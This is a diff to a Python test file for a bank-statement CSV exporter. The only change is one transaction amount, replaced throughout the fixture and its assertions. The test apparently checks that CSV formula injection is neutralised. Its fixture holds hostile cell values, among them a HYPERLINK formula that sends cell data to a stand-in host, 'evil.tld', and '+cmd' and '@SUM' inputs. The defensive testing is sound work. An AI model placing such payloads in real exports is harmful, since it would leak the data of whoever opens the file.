@@ -292,7 +292,7 @@ def _injection_report():
         transaction_id="t1",
         booking_date=date(2024, 1, 2),
         description='=HYPERLINK("http://evil.tld?leak="&A1)',
-        amount=Decimal("-24418.52"),
+        amount=Decimal("-21304.16"),
         balance=Decimal("-100.00"),
         counterparty="+cmd",
         reference="@SUM(1)",
@@ -312,20 +312,20 @@ def test_csv_formula_injection_neutralised():
     assert std["counterparty"] == "'+cmd"
     assert std["reference"] == "'@SUM(1)"
     assert std["source_file"] == "'-evil.pdf"
-    assert std["amount"] == "-24418.52"
+    assert std["amount"] == "-21304.16"
     assert std["balance"] == "-100.00"
 
     wide = next(iter(csv.DictReader(io.StringIO(wide_csv(_injection_report())))))
     assert wide["extra.note"] == "'\tx"
     assert wide["extra.ok"] == "fine"
-    assert wide["amount"] == "-24418.52"
+    assert wide["amount"] == "-21304.16"
 
     rows = list(csv.reader(io.StringIO(dialect_csv(_injection_report(), "handelsbanken")), delimiter=";"))
     header, row = rows[0], rows[1]
     rec = dict(zip(header, row, strict=True))
     assert rec["Text"].startswith("'=HYPERLINK")
     assert rec["Meddelande"] == "'@SUM(1)"
-    assert rec["Belopp"] == "-24418,52"
+    assert rec["Belopp"] == "-21304,16"
 
 
 def test_build_service_defuses_stdlib_xml():
